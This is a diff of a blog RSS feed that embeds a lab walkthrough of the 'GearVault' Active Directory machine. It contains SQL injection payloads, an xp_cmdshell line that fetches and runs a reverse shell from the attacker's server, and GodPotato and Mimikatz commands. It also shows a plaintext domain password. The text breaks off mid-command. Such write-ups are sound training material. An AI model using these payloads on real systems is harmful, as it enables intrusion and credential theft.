@@ -1,59 +1,327 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Godpotato on Null Blog</title>
     <link>https://nvru.github.io/tags/godpotato/</link>
     <description>Recent content in Godpotato on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Sat, 21 Nov 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/godpotato/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Sat, 21 Nov 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/godpotato/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>GearVault - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/gearvault/</link>
       <pubDate>Sat, 21 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/gearvault/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;192.168.211.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Domain Controller:&lt;/strong&gt; &lt;code&gt;10.0.0.4&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Web Server:&lt;/strong&gt; &lt;code&gt;10.0.0.5&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Medium&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; Windows / Active Directory&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Creator:&lt;/strong&gt; &lt;a href=&#34;https://www.linkedin.com/in/marc-w-5346a3267/&#34;&gt;Marc W.&lt;/a&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the GearVault domain, gain initial access through a SQL injection in the shop web application, escalate to &lt;code&gt;NT AUTHORITY\SYSTEM&lt;/code&gt; on the web server using &lt;code&gt;SeImpersonatePrivilege&lt;/code&gt;, recover domain credentials, and pivot to the Domain Controller through Active Directory permission abuse and a backup operator account.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;domain-controller&#34;&gt;Domain Controller&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT      STATE SERVICE
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;53/tcp    open  domain
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;88/tcp    open  kerberos-sec
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;135/tcp   open  msrpc
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;139/tcp   open  netbios-ssn
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;389/tcp   open  ldap
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;445/tcp   open  microsoft-ds
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;464/tcp   open  kpasswd5
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;593/tcp   open  ncacn_http
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;636/tcp   open  tcpwrapped
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3268/tcp  open  ldap
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3269/tcp  open  tcpwrapped
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3389/tcp  open  ms-wbt-server
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;5985/tcp  open  http
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;9389/tcp  open  mc-nmf
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49664/tcp open  msrpc
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49666/tcp open  msrpc
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49671/tcp open  msrpc
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49674/tcp open  msrpc
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49675/tcp open  msrpc
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49676/tcp open  ncacn_http
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49699/tcp open  msrpc
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49711/tcp open  msrpc
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49714/tcp open  msrpc
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The Domain Controller exposed the expected Active Directory services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the GearVault machine (Medium Windows / Active Directory).</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>192.168.211.2</code></li>
+<li><strong>Domain Controller:</strong> <code>10.0.0.4</code></li>
+<li><strong>Web Server:</strong> <code>10.0.0.5</code></li>
+<li><strong>Difficulty:</strong> <code>Medium</code></li>
+<li><strong>OS:</strong> Windows / Active Directory</li>
+<li><strong>Creator:</strong> <a href="https://www.linkedin.com/in/marc-w-5346a3267/">Marc W.</a></li>
+</ul>
+<p>The objective was to enumerate the GearVault domain, gain initial access through a SQL injection in the shop web application, escalate to <code>NT AUTHORITY\SYSTEM</code> on the web server using <code>SeImpersonatePrivilege</code>, recover domain credentials, and pivot to the Domain Controller through Active Directory permission abuse and a backup operator account.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="domain-controller">Domain Controller</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT      STATE SERVICE
+</span></span><span style="display:flex;"><span>53/tcp    open  domain
+</span></span><span style="display:flex;"><span>88/tcp    open  kerberos-sec
+</span></span><span style="display:flex;"><span>135/tcp   open  msrpc
+</span></span><span style="display:flex;"><span>139/tcp   open  netbios-ssn
+</span></span><span style="display:flex;"><span>389/tcp   open  ldap
+</span></span><span style="display:flex;"><span>445/tcp   open  microsoft-ds
+</span></span><span style="display:flex;"><span>464/tcp   open  kpasswd5
+</span></span><span style="display:flex;"><span>593/tcp   open  ncacn_http
+</span></span><span style="display:flex;"><span>636/tcp   open  tcpwrapped
+</span></span><span style="display:flex;"><span>3268/tcp  open  ldap
+</span></span><span style="display:flex;"><span>3269/tcp  open  tcpwrapped
+</span></span><span style="display:flex;"><span>3389/tcp  open  ms-wbt-server
+</span></span><span style="display:flex;"><span>5985/tcp  open  http
+</span></span><span style="display:flex;"><span>9389/tcp  open  mc-nmf
+</span></span><span style="display:flex;"><span>49664/tcp open  msrpc
+</span></span><span style="display:flex;"><span>49666/tcp open  msrpc
+</span></span><span style="display:flex;"><span>49671/tcp open  msrpc
+</span></span><span style="display:flex;"><span>49674/tcp open  msrpc
+</span></span><span style="display:flex;"><span>49675/tcp open  msrpc
+</span></span><span style="display:flex;"><span>49676/tcp open  ncacn_http
+</span></span><span style="display:flex;"><span>49699/tcp open  msrpc
+</span></span><span style="display:flex;"><span>49711/tcp open  msrpc
+</span></span><span style="display:flex;"><span>49714/tcp open  msrpc
+</span></span></code></pre></div><p>The Domain Controller exposed the expected Active Directory services:</p>
+<ul>
+<li><strong>53</strong> - DNS</li>
+<li><strong>88 / 464</strong> - Kerberos</li>
+<li><strong>135 / 593 / 49664-49714</strong> - RPC</li>
+<li><strong>139</strong> - NetBIOS</li>
+<li><strong>389 / 636</strong> - LDAP / LDAPS</li>
+<li><strong>445</strong> - SMB</li>
+<li><strong>3268 / 3269</strong> - Global Catalog</li>
+<li><strong>3389</strong> - RDP</li>
+<li><strong>5985</strong> - WinRM</li>
+<li><strong>9389</strong> - AD Web Services</li>
+</ul>
+<hr>
+<h3 id="web-server">Web Server</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE
+</span></span><span style="display:flex;"><span>80/tcp   open  http
+</span></span><span style="display:flex;"><span>3389/tcp open  ms-wbt-server
+</span></span></code></pre></div><p>The web server exposed only:</p>
+<ul>
+<li><strong>80</strong> - HTTP</li>
+<li><strong>3389</strong> - RDP</li>
+</ul>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="web-server-http-enumeration">Web Server HTTP Enumeration</h3>
+<p>Visiting port <strong>80</strong> redirected to <code>www.gearvault.local</code>.</p>
+<p><img alt="Redirect" loading="lazy" src="/images/hsm/gearvault/01.png"></p>
+<p>I added the hostname to <code>/etc/hosts</code>.</p>
+<p><img alt="Hosts entry" loading="lazy" src="/images/hsm/gearvault/02.png"></p>
+<p>The site then loaded successfully.</p>
+<p><img alt="Main website" loading="lazy" src="/images/hsm/gearvault/03.png"></p>
+<p>Manual enumeration revealed a subdomain:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>shop.gearvault.local
+</span></span></code></pre></div><p><img alt="Shop subdomain" loading="lazy" src="/images/hsm/gearvault/04.png"></p>
+<p>The site also disclosed team names.</p>
+<p><img alt="Team names" loading="lazy" src="/images/hsm/gearvault/05.png"></p>
+<p>The careers page explained how their infrastructure worked:</p>
+<blockquote>
+<p>Our shop and warehouse run on a Windows-based environment - from the point-of-sale tills to the online store on IIS and our SQL Server stock database. Our small IT team keeps it all humming, so a feel for Windows Server, Active Directory and a bit of PowerShell goes a long way in our technical roles.</p>
+</blockquote>
+<p><img alt="Careers page" loading="lazy" src="/images/hsm/gearvault/06.png"></p>
+<p>The page also revealed the website administrator and the names of the managing directors.</p>
+<p><img alt="Names" loading="lazy" src="/images/hsm/gearvault/07.png"></p>
+<hr>
+<h3 id="shop-subdomain">Shop Subdomain</h3>
+<p>The shop subdomain loaded correctly.</p>
+<p><img alt="Shop page" loading="lazy" src="/images/hsm/gearvault/08.png"></p>
+<p>The search field reflected whatever I typed, so I tested it for SQL injection.</p>
+<p><img alt="Search reflection" loading="lazy" src="/images/hsm/gearvault/09.png"></p>
+<p>Breaking out of the query produced a detailed SQL error, which also leaked the web root path:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Source File: c:\inetpub\wwwroot\Default.aspx
+</span></span><span style="display:flex;"><span>Line: 43
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>SqlException (0x80131904): Incorrect syntax near &#39;os&#39;.
+</span></span></code></pre></div><p><img alt="SQL error" loading="lazy" src="/images/hsm/gearvault/10.png"></p>
+<p>The injection was confirmed with a time-based payload:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#66d9ef">search</span><span style="color:#f92672">=</span><span style="color:#ae81ff">1</span><span style="color:#f92672">%</span><span style="color:#e6db74">&#39;;WAITFOR DELAY &#39;</span><span style="color:#ae81ff">0</span>:<span style="color:#ae81ff">0</span>:<span style="color:#ae81ff">5</span><span style="color:#e6db74">&#39;--
+</span></span></span></code></pre></div><p>The query required six columns, with the second column being the visible one. The active database user was <code>db_owner</code>, which meant it might be possible to escalate to <code>sysadmin</code> using the trusted database technique documented in HackTricks.</p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://hacktricks.wiki/en/network-services-pentesting/pentesting-mssql-microsoft-sql-server/index.html#mssql-privilege-escalation">https://hacktricks.wiki/en/network-services-pentesting/pentesting-mssql-microsoft-sql-server/index.html#mssql-privilege-escalation</a></li>
+</ul>
+<p><img alt="db_owner" loading="lazy" src="/images/hsm/gearvault/11.png"></p>
+<p>Database version:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#e6db74">&#39; UNION SELECT 1, @@version, &#39;</span><span style="color:#ae81ff">3</span><span style="color:#e6db74">&#39;,4,5,&#39;</span><span style="color:#ae81ff">6</span><span style="color:#e6db74">&#39; -- -
+</span></span></span></code></pre></div><p><img alt="Database version" loading="lazy" src="/images/hsm/gearvault/12.png"></p>
+<p>Database name:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#e6db74">&#39; UNION SELECT 1, DB_NAME(), &#39;</span><span style="color:#ae81ff">3</span><span style="color:#e6db74">&#39;,4,5,&#39;</span><span style="color:#ae81ff">6</span><span style="color:#e6db74">&#39; -- -
+</span></span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>GearVaultShop
+</span></span></code></pre></div><p><img alt="Database name" loading="lazy" src="/images/hsm/gearvault/13.png"></p>
+<p>Checking trustworthy databases:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#e6db74">&#39; UNION SELECT 1, name, CAST(b.is_trustworthy_on AS NVARCHAR(10)), 4,5,&#39;</span><span style="color:#ae81ff">6</span><span style="color:#e6db74">&#39;
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">FROM master..sysdatabases AS a
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">INNER JOIN sys.databases AS b ON a.name = b.name -- -
+</span></span></span></code></pre></div><p>Database roles:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#e6db74">&#39; UNION SELECT 1, STRING_AGG(CONCAT(rp.name, &#39;</span> <span style="color:#f92672">-&gt;</span> <span style="color:#e6db74">&#39;, mp.name), &#39;</span>, <span style="color:#e6db74">&#39;)
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">COLLATE DATABASE_DEFAULT, &#39;</span><span style="color:#ae81ff">3</span><span style="color:#e6db74">&#39;,4,5,&#39;</span><span style="color:#ae81ff">6</span><span style="color:#e6db74">&#39;
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">FROM GearVaultShop.sys.database_role_members drm
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">JOIN GearVaultShop.sys.database_principals rp ON drm.role_principal_id = rp.principal_id
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">JOIN GearVaultShop.sys.database_principals mp ON drm.member_principal_id = mp.principal_id -- -
+</span></span></span></code></pre></div><p><img alt="Database roles" loading="lazy" src="/images/hsm/gearvault/14.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="db_owner--sysadmin">db_owner → sysadmin</h3>
+<p>I created a stored procedure that would add the <code>shop_svc</code> user to the <code>sysadmin</code> server role:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#ae81ff">1</span>;<span style="color:#66d9ef">EXEC</span>(<span style="color:#e6db74">&#39;CREATE OR ALTER PROCEDURE dbo.sp_elevate_me
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">WITH EXECUTE AS OWNER
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">AS
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">EXEC master.dbo.sp_addsrvrolemember &#39;&#39;shop_svc&#39;&#39;, &#39;&#39;sysadmin&#39;&#39;;&#39;</span>);
+</span></span></code></pre></div><p>The first attempts returned errors, so I sent the request through the product page instead.</p>
+<p><img alt="Product page" loading="lazy" src="/images/hsm/gearvault/15.png"></p>
+<p>The procedure was created without errors.</p>
+<p><img alt="Stored procedure created" loading="lazy" src="/images/hsm/gearvault/16.png"></p>
+<p>I executed the stored procedure.</p>
+<p><img alt="Execute stored procedure" loading="lazy" src="/images/hsm/gearvault/17.png"></p>
+<p>Confirmation:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#ae81ff">1</span>;<span style="color:#66d9ef">SELECT</span> is_srvrolemember(<span style="color:#e6db74">&#39;sysadmin&#39;</span>)
+</span></span></code></pre></div><p>And from the default injection point:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#e6db74">&#39; UNION SELECT 1, CAST(IS_SRVROLEMEMBER(&#39;</span>sysadmin<span style="color:#e6db74">&#39;) AS VARCHAR(10)), &#39;</span><span style="color:#ae81ff">3</span><span style="color:#e6db74">&#39;,4,5,&#39;</span><span style="color:#ae81ff">6</span><span style="color:#e6db74">&#39; -- -
+</span></span></span></code></pre></div><p><img alt="sysadmin check" loading="lazy" src="/images/hsm/gearvault/18.png"></p>
+<p><img alt="sysadmin confirmed" loading="lazy" src="/images/hsm/gearvault/19.png"></p>
+<hr>
+<h3 id="command-execution-through-xp_cmdshell">Command Execution Through xp_cmdshell</h3>
+<p>Next I enabled <code>xp_cmdshell</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#ae81ff">1</span>;<span style="color:#66d9ef">EXEC</span> sp_configure <span style="color:#e6db74">&#39;show advanced options&#39;</span>, <span style="color:#ae81ff">1</span>; RECONFIGURE;
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">EXEC</span> sp_configure <span style="color:#e6db74">&#39;xp_cmdshell&#39;</span>, <span style="color:#ae81ff">1</span>; RECONFIGURE;
+</span></span></code></pre></div><p><img alt="Enable xp_cmdshell" loading="lazy" src="/images/hsm/gearvault/20.png"></p>
+<p>Confirmed with:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#e6db74">&#39; UNION SELECT
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">1,
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">CASE
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">WHEN EXISTS (
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">SELECT 1
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">FROM sys.configurations
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">WHERE name = &#39;</span>xp_cmdshell<span style="color:#e6db74">&#39;
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">AND value_in_use = 1
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">)
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">THEN &#39;</span>Enabled<span style="color:#e6db74">&#39;
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">ELSE &#39;</span>Disabled<span style="color:#e6db74">&#39;
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">END,
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">&#39;</span><span style="color:#ae81ff">3</span><span style="color:#e6db74">&#39;, 4, 5, &#39;</span><span style="color:#ae81ff">6</span><span style="color:#e6db74">&#39; -- -
+</span></span></span></code></pre></div><p><img alt="xp_cmdshell enabled" loading="lazy" src="/images/hsm/gearvault/21.png"></p>
+<p>I hosted a PowerShell reverse shell on my web server and used <code>xp_cmdshell</code> to download and execute it:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#ae81ff">1</span>; <span style="color:#66d9ef">EXEC</span> xp_cmdshell <span style="color:#e6db74">&#39;powershell -c &#34;Invoke-WebRequest -Uri http://192.168.211.2/shell.ps1 | IEX&#34;&#39;</span>;
+</span></span></code></pre></div><p>This returned a shell as <code>mssqlserver</code> on the web server.</p>
+<p><img alt="Shell as mssqlserver" loading="lazy" src="/images/hsm/gearvault/22.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="web-server-mssqlserver--system">Web Server: mssqlserver → SYSTEM</h3>
+<p>Enumerating user directories did not reveal anything useful.</p>
+<p><img alt="User directories" loading="lazy" src="/images/hsm/gearvault/23.png"></p>
+<p>However, the <code>mssqlserver</code> account had <code>SeImpersonatePrivilege</code> enabled, which allowed escalation to <code>NT AUTHORITY\SYSTEM</code> with GodPotato.</p>
+<p><img alt="SeImpersonatePrivilege" loading="lazy" src="/images/hsm/gearvault/24.png"></p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://github.com/BeichenDream/GodPotato">https://github.com/BeichenDream/GodPotato</a></li>
+</ul>
+<p>Before escalating, I uploaded SharpHound through Penelope and collected Active Directory data:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>./SharpHound.exe -c all
+</span></span></code></pre></div><p><img alt="SharpHound" loading="lazy" src="/images/hsm/gearvault/25.png"></p>
+<p>BloodHound showed that <code>b.brown</code> had an active session on the web server, making credential extraction from memory a possibility once I had SYSTEM privileges.</p>
+<p><img alt="BloodHound session" loading="lazy" src="/images/hsm/gearvault/26.png"></p>
+<p>I added the web server hostname to <code>/etc/hosts</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>shop-web01.gearvault.local
+</span></span></code></pre></div><p>I verified the privilege with GodPotato:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>./GodPotato-NET4.exe -cmd <span style="color:#e6db74">&#34;cmd /c whoami&#34;</span>
+</span></span></code></pre></div><p><img alt="GodPotato whoami" loading="lazy" src="/images/hsm/gearvault/27.png"></p>
+<p>Then I used it to launch a reverse shell as <code>NT AUTHORITY\SYSTEM</code>.</p>
+<p><img alt="SYSTEM shell" loading="lazy" src="/images/hsm/gearvault/28.png"></p>
+<p>The user flag was stored on the Administrator desktop:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>type C:\Users\Administrator\Desktop\user.txt
+</span></span></code></pre></div><p><img alt="User flag" loading="lazy" src="/images/hsm/gearvault/29.png"></p>
+<hr>
+<h3 id="credential-recovery">Credential Recovery</h3>
+<p>With SYSTEM privileges, I uploaded Mimikatz and dumped LSA secrets:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>./mimikatz.exe <span style="color:#e6db74">&#34;privilege::debug&#34;</span> <span style="color:#e6db74">&#34;lsadump::secrets&#34;</span> <span style="color:#e6db74">&#34;exit&#34;</span>
+</span></span></code></pre></div><p><img alt="Mimikatz" loading="lazy" src="/images/hsm/gearvault/30.png"></p>
+<p>One of the recovered secrets was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>M$MachineBoundCertificate
+</span></span></code></pre></div><p><img alt="Recovered secret" loading="lazy" src="/images/hsm/gearvault/31.png"></p>
+<p>I also checked the Winlogon registry key:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>reg query <span style="color:#e6db74">&#34;HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon&#34;</span>
+</span></span></code></pre></div><p>It showed auto-logon configured for <code>b.brown</code> in the <code>GEARVAULT</code> domain.</p>
+<hr>
+<h2 id="domain-controller-1">Domain Controller</h2>
+<h3 id="smb-enumeration">SMB Enumeration</h3>
+<p>I identified the Domain Controller with NetExec:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.0.0.4
+</span></span></code></pre></div><p><img alt="NetExec DC" loading="lazy" src="/images/hsm/gearvault/32.png"></p>
+<p>The machine was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>DC01.gearvault.local
+</span></span></code></pre></div><p>I added it to <code>/etc/hosts</code> and checked the shares available to <code>b.brown</code> using the recovered password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb DC01.gearvault.local -u b.brown -p <span style="color:#e6db74">&#39;BrowN!!!2026&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="Shares" loading="lazy" src="/images/hsm/gearvault/33.png"></p>
+<hr>
+<h3 id="bbrown--mkelly">b.brown → m.kelly</h3>
+<p>Because the IT Help Desk group had <code>GenericAll</code> over <code>m.kelly</code>, I changed her password with bloodyAD:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodyAD --host DC01.gearvault.local -d gearvault.local <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -u <span style="color:#e6db74">&#39;b.brown&#39;</span> -p <span style="color:#e6db74">&#39;BrowN!!!2026&#39;</span> <span style="color:#ae81ff">\
